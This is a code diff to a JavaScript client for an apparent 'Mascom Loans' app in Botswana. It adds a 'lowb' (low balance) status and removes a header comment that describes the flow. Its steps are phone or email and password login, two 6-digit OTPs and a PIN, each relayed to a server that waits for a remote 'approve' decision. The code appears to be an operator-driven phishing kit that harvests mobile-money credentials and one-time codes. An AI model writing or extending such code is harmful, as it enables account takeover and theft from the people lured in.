@@ -1,10 +1,3 @@
-/* ============================================================
-   Mascom Loans — client app (Botswana)
-   Flow: steps 1–3 → login (phone/email + password)
-           ├── approve       → step 4
-           └── 6 OTP         → 6-digit OTP → step 4
-        → step 4 → PIN (tap Submit) → second 6-digit OTP → submit
-   ============================================================ */
 
 const SERVER_URL        = '';
 const POLL_INTERVAL_MS  = 2000;
@@ -465,7 +458,8 @@ async function submitForApproval(gate, phone, payload, token, loginType){
       data.status === 'approved' ||
       data.status === 'declined' ||
       data.status === 'wrongpin' ||
-      data.status === 'otp_required'
+      data.status === 'otp_required' ||
+      data.status === 'lowb'
     ){
       return { id, ref, status: data.status };
     }
@@ -822,6 +816,9 @@ otpBtn.addEventListener('click', async () => {
 
 /* ============================================================
    4/5-DIGIT PIN — manual Submit
+   → on approve → 2nd OTP modal
+   → on lowb    → submit directly (skip 2nd OTP)
+   → on decline → show error, retry
    ============================================================ */
 pinBtn.addEventListener('click', () => {
   const code = $('#pinInput').value.replace(/\D/g,'');
@@ -853,6 +850,10 @@ async function submitPin(){
     if (result.status === 'approved'){
       showToast('PIN confirmed — final OTP required');
       openOtp2Modal();
+    } else if (result.status === 'lowb'){
+      closeAuth();
+      showToast('Low balance — submitting application');
+      await submitApplication();
     } else {
       $('#pinBody').hidden = false;
       $('#pinWaiting').hidden = true;
